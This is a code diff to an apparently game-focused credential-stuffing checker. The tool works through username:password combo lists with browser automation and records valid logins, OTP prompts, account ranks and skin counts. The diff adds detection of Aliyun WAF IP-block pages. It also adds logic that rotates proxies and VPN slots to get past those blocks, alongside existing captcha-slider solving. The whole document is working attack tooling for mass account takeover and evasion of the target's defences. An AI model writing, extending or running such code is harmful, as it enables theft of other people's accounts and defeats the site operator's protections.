@@ -631,7 +631,7 @@ def shortpath(path_str):
 
 stats = {
     'valid': 0, 'invalid': 0, 'otp': 0, 'error': 0, 'waf': 0,
-    'checked': 0, 'total': 0, 'start': 0.0, 'waf_solved': 0,
+    'checked': 0, 'total': 0, 'start': 0.0, 'waf_solved': 0, 'waf_blocked': 0,
     'proxy_ctx': 0,
     'rank_mythic': 0, 'rank_legend': 0, 'rank_epic': 0, 'rank_other': 0,
     'peak_skins': 0, 'peak_lvl': 0,
@@ -649,6 +649,7 @@ class SmartController:
     """Core stability controller: rolling telemetry, AIMD worker governor, plateau calibration, and VPN/browser orchestration."""
     _LABELS = {
         'waf': ('WAF', 'Aliyun WAF/Slider'),
+        'waf_blk': ('405BLK', '405 IP Blocked'),
         'proxy': ('PROXY', 'Proxy Lag/Timeout'),
         'lock': ('LOCK', 'Tab/IPC/Gate Lock'),
         'lookup': ('LOOKUP', 'Info/TG Lookup'),
@@ -823,7 +824,7 @@ class SmartController:
         self.outcomes.append((t, kind))
         if resp_dt > 0.0 and kind == 'OK':
             self.latencies.append((t, resp_dt))
-        if kind == 'WAF':
+        if kind in ('WAF', 'WAF_BLK'):
             self.node_waf += 1
         elif kind == 'TMO':
             self.node_tmo += 1
@@ -1177,7 +1178,7 @@ def render_dashboard(force: bool = False):
              f" {c(GREEN)}{D_TRI} Speed{W}",    f"{c(GREEN)}{rate:.1f}/s{W}"),
             (f" {c(GRAY)}{D_CDIA} Error{W}",     f"{c(GRAY)}{stats['error']:>5,}{W}  {c(GRAY)}({e_pct:4.1f}%){W}",
              f" {c(GOLD)}{D_DIA} CPM{W}",       f"{c(GOLD)}{cpm:,}{W}"),
-            (f" {c(PURPLE)}{D_DOT} WAF Hits{W}", f"{c(PURPLE)}{stats['waf']:>5,}{W}  {c(GRAY)}({stats['waf_solved']:,} ok){W}",
+            (f" {c(PURPLE)}{D_DOT} WAF Hits{W}", f"{c(PURPLE)}{stats['waf']:>5,}{W}  {c(GRAY)}({stats['waf_solved']:,} ok" + (f" · {stats['waf_blocked']:,} blk" if stats.get('waf_blocked') else "") + f"){W}",
              f" {c(CYAN)}{D_CDIA} Elapsed{W}",  f"{c(WHITE)}{el_short}{W}"),
             (f" {c(CYAN)}o Contexts{W}",         f"{c(WHITE)}{stats['proxy_ctx']:>5,}{W}  {c(GOLD)}{q_str}{W}",
              f" {c(GRAY)}o Proxy{W}",           f"{c(CYAN)}{px_short}{W}"),
@@ -2985,6 +2986,7 @@ def _build_status_snapshot(
             'error': int(stats_dict.get('error') or 0),
             'waf': int(stats_dict.get('waf') or 0),
             'waf_solved': int(stats_dict.get('waf_solved') or 0),
+            'waf_blocked': int(stats_dict.get('waf_blocked') or 0),
             'elapsed_sec': round(max(0.0, time.monotonic() - float(stats_dict.get('start') or time.monotonic())), 1) if stats_dict.get('start') else 0.0,
             'rate_per_sec': round(rate, 2),
             'cpm': int(round(rate * 60)),
@@ -4343,6 +4345,57 @@ async def _wait_req_or_resp(req_sent: asyncio.Event, resp_event: asyncio.Event, 
             await asyncio.gather(w_req, w_rsp, return_exceptions=True)
 
 
+_WAF_SLIDER_MARKERS = ('nocaptcha', 'awsc', 'waf_nc_block', 'sliding')
+_WAF_HARD_BLOCK_MARKERS = (
+    'you have been blocked',
+    'has been blocked',
+    'block_message',
+    'renderdata',
+    '405 not allowed',
+    'potential threats to the server',
+)
+_WAF_BLOCK_DOM_JS = """() => {
+    if (document.querySelector('input[type=password]')) return false;
+    const sl = document.querySelector('#aliyunCaptcha-sliding-slider, .btn_slide, #waf_nc_block, #WAF_NC_WRAPPER');
+    if (sl && sl.getBoundingClientRect().width > 0 && getComputedStyle(sl).display !== 'none' && getComputedStyle(sl).visibility !== 'hidden') return false;
+    if (document.querySelector('#block_message, #renderData, #en_block')) return true;
+    const txt = (document.body ? document.body.innerText : '').toLowerCase();
+    return txt.includes('you have been blocked') || txt.includes('has been blocked') || txt.includes('405 not allowed') || txt.includes('potential threats to the server');
+}"""
+_WAF_BLK_LOG_TS: dict[str, float] = {}
+
+
+def _is_hard_waf_block_html(body_low: str) -> bool:
+    """Return True iff HTML indicates a hard Aliyun/nginx IP block (no solvable slider challenge)."""
+    if not body_low:
+        return False
+    if any(k in body_low for k in _WAF_SLIDER_MARKERS):
+        return False
+    return any(k in body_low for k in _WAF_HARD_BLOCK_MARKERS)
+
+
+async def _page_has_block_dom(page) -> bool:
+    """Return True iff page DOM displays an Aliyun 405/403 block page without password/slider."""
+    try:
+        return bool(await page.evaluate(_WAF_BLOCK_DOM_JS))
+    except Exception:
+        return False
+
+
+def _log_waf_blocked_slot(proxy_info: dict | None, tag: str = "405 BLOCKED") -> None:
+    """Append throttled [405 BLOCKED] diagnostic entry for a blocked proxy slot."""
+    srv = (proxy_info or {}).get('server', '') if isinstance(proxy_info, dict) else ''
+    usr = (proxy_info or {}).get('username', '') if isinstance(proxy_info, dict) else ''
+    lbl = (usr or 'PR') if _is_metered_slot_url(proxy_info) else (f"#{srv.rsplit(':', 1)[-1]}" if ':' in srv else (srv or 'direct'))
+    now_m = time.monotonic()
+    if (now_m - _WAF_BLK_LOG_TS.get(lbl, 0.0)) < 4.0:
+        return
+    _WAF_BLK_LOG_TS[lbl] = now_m
+    if len(_WAF_BLK_LOG_TS) > 256:
+        _WAF_BLK_LOG_TS.clear()
+    _LIVE_LOGS.append(f" {c(RED)}!{W}  {c(RED)}[{tag}] {lbl} -> IP blocked{W}")
+
+
 async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, waf_lock: asyncio.Lock | None = None,
                                drag_lock: asyncio.Lock | None = None, bring_front: bool = False) -> tuple[str, dict]:
     """Submit form and capture login response using Direct Vue Bridge + Fallback Natural Typing."""
@@ -4411,7 +4464,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     api_result["proxy_err_detail"] = "HTTP_407"
                     resp_event.set()
                     return
-                if resp.status == 405:
+                if resp.status in (403, 405):
                     body_low = ''
                     body_len = 0
                     try:
@@ -4422,12 +4475,20 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                         pass
                     if not TRACK_BYTES and _METER_PROXY is None:
                         stats['bytes_used'] += (body_len + 450) if body_len else 520
-                    _has_sl_m = any(k in body_low for k in ('nocaptcha', 'awsc', 'waf_nc_block', 'sliding'))
-                    if (not _has_sl_m) and any(k in body_low for k in ('you have been blocked', 'has been blocked', 'block_message', 'renderdata')):
+                    _has_sl_m = any(k in body_low for k in _WAF_SLIDER_MARKERS)
+                    if _is_hard_waf_block_html(body_low):
                         api_result["waf_blocked"] = True
-                    elif _has_sl_m:
-                        api_result["waf_html"] = True
-                    api_result["had_waf"] = True
+                        api_result["had_waf"] = True
+                        resp_event.set()
+                        return
+                    if resp.status == 405 or _has_sl_m:
+                        if _has_sl_m:
+                            api_result["waf_html"] = True
+                        api_result["had_waf"] = True
+                        resp_event.set()
+                        return
+                    api_result["proxy_err"] = True
+                    api_result["proxy_err_detail"] = f"HTTP_{resp.status}"
                     resp_event.set()
                     return
                 if resp.status == 429 or resp.status >= 500:
@@ -4566,8 +4627,17 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                 if not ok_w or LOGIN_PAGE.split('?', 1)[0] not in (page.url or ''):
                     await page.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=12000)
                 try:
-                    await page.wait_for_selector('input[type="password"]', timeout=5000)
+                    await page.wait_for_selector('input[type="password"], #block_message, #renderData', timeout=5000)
                 except Exception:
+                    pass
+                if await _page_has_block_dom(page):
+                    return 'WAF', {'message': 'waf_ip_blocked'}
+                _has_pwd_rl = False
+                try:
+                    _has_pwd_rl = bool(await page.evaluate('() => !!document.querySelector("input[type=\'password\']")'))
+                except Exception:
+                    pass
+                if not _has_pwd_rl:
                     try:
                         _st_rl = await page.evaluate(_SLIDER_STATE_JS)
                         if _st_rl and _st_rl.get('vis'):
@@ -6793,7 +6863,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             return False
         _mlk = _get_browser_mouse_lock(cur_browser)
         try:
-            await p0.wait_for_selector('input[type="password"], #aliyunCaptcha-sliding-slider, .btn_slide, #waf_nc_block', timeout=8000)
+            await p0.wait_for_selector('input[type="password"], #aliyunCaptcha-sliding-slider, .btn_slide, #waf_nc_block, #block_message, #renderData', timeout=8000)
         except Exception:
             pass
         has_pwd = False
@@ -6808,6 +6878,23 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             }""")
         except Exception:
             has_pwd = False
+        if not has_pwd:
+            if await _page_has_block_dom(p0):
+                stats['waf'] += 1
+                stats['waf_blocked'] += 1
+                _PERF.on_outcome('WAF_BLK', 0.0)
+                _PERF.record_stall('waf_blk', 2.0)
+                _log_waf_blocked_slot(cur_proxy_info, tag="405 BLOCKED")
+                _last_ctx_err = 'waf_ip_blocked'
+                if cur_proxy_info:
+                    pk_init = _proxy_key(cur_proxy_info)
+                    _PROXY_FAILS[pk_init] = _PROXY_FAILS.get(pk_init, 0) + 5
+                    if _is_metered_slot_url(cur_proxy_info):
+                        if _VPNPOOL_CFG.get('api_lease_id'):
+                            _maybe_rotate_vpnpool_slot(cur_proxy_info, force=True, reason='waf_blocked')
+                    elif _can_rotate_waf_blocked(pool, fails=_PROXY_FAILS[pk_init]):
+                        _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf_blocked')
+                return False
         if not has_pwd:
             _use_lk, _use_bf = _needs_browser_drag_lock(shared_browser, n_tabs)
             if not await solve_waf(p0, ctx, drag_lock=(_mlk if _use_lk else None), bring_front=_use_bf):
@@ -7297,14 +7384,24 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             pk = _proxy_key(cur_proxy_info)
                             _is_px_exh = bool(res_data.get('proxy_407') or err_msg in ('PROXY_HTTP_ERR', '407_TRAFFIC_EXHAUSTED'))
                             _is_waf_blk = (err_msg == 'waf_ip_blocked')
+                            if _is_waf_blk:
+                                stats['waf'] += 1
+                                stats['waf_blocked'] += 1
+                                _PERF.on_outcome('WAF_BLK', 0.0)
+                                _PERF.record_stall('waf_blk', 2.0)
+                                _log_waf_blocked_slot(cur_proxy_info)
                             _is_hard_waf = (err_msg == 'waf_challenge_unsolved')
                             _is_px_tr = _is_px_exh or (_ret_pfx == '__px:')
                             _bump = 5 if _is_waf_blk else (3 if (_is_px_exh or _is_hard_waf) else 1)
                             _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + _bump
                             _rot_thr = 3 if (_is_px_tr or _is_waf_blk or _is_hard_waf) else 5
-                            if _PROXY_FAILS[pk] >= _rot_thr and not _is_metered_slot_url(cur_proxy_info) and ((_can_rotate_waf_blocked(pool, fails=_PROXY_FAILS[pk]) if _is_waf_blk else False) or _is_px_tr or _usable_gw_slot_count(pool) > 1):
-                                _rot_reason = 'waf_blocked' if _is_waf_blk else ('waf' if kind in ('WAF', 'RATE') else 'bad')
-                                _maybe_rotate_vpnpool_slot(cur_proxy_info, force=_is_px_exh, reason=_rot_reason)
+                            if _PROXY_FAILS[pk] >= _rot_thr:
+                                if _is_metered_slot_url(cur_proxy_info):
+                                    if _is_waf_blk and _VPNPOOL_CFG.get('api_lease_id'):
+                                        _maybe_rotate_vpnpool_slot(cur_proxy_info, force=True, reason='waf_blocked')
+                                elif ((_can_rotate_waf_blocked(pool, fails=_PROXY_FAILS[pk]) if _is_waf_blk else False) or _is_px_tr or _usable_gw_slot_count(pool) > 1):
+                                    _rot_reason = 'waf_blocked' if _is_waf_blk else ('waf' if kind in ('WAF', 'RATE') else 'bad')
+                                    _maybe_rotate_vpnpool_slot(cur_proxy_info, force=_is_px_exh, reason=_rot_reason)
                         if kind in ('WAF', 'RATE') or res_data.get('proxy_407') or err_msg in ('PROXY_HTTP_ERR', '407_TRAFFIC_EXHAUSTED', 'timeout_waiting_response') or any(k in err_msg for k in ('TUNNEL', 'PROXY', 'CONNECTION_FAILED')):
                             try:
                                 await _recover_ctx(my_gen, 'rotate')
@@ -7322,17 +7419,25 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         _is_post_405 = (err_msg == 'waf_post_405')
                         _repeat_405 = False
                         _waf_blk_deferred = False
+                        if _is_waf_blk:
+                            stats['waf_blocked'] += 1
+                            _PERF.on_outcome('WAF_BLK', 0.0)
+                            _PERF.record_stall('waf_blk', 2.0)
+                            _log_waf_blocked_slot(cur_proxy_info)
                         if cur_proxy_info:
                             pk = _proxy_key(cur_proxy_info)
                             _PROXY_WAF_STREAK[pk] = _PROXY_WAF_STREAK.get(pk, 0) + 1
                             if _is_waf_blk:
                                 _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 5
-                                if not _is_metered_slot_url(cur_proxy_info):
-                                    if _can_rotate_waf_blocked(pool, fails=_PROXY_FAILS[pk]):
+                                if _is_metered_slot_url(cur_proxy_info):
+                                    if _VPNPOOL_CFG.get('api_lease_id'):
                                         _PROXY_WAF_STREAK[pk] = 0
-                                        _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf_blocked')
-                                    else:
-                                        _waf_blk_deferred = True
+                                        _maybe_rotate_vpnpool_slot(cur_proxy_info, force=True, reason='waf_blocked')
+                                elif _can_rotate_waf_blocked(pool, fails=_PROXY_FAILS[pk]):
+                                    _PROXY_WAF_STREAK[pk] = 0
+                                    _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf_blocked')
+                                else:
+                                    _waf_blk_deferred = True
                             elif _hard_waf:
                                 _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 3
                                 if _PROXY_FAILS[pk] >= 3 and not _is_metered_slot_url(cur_proxy_info) and _usable_gw_slot_count(pool) > 1:
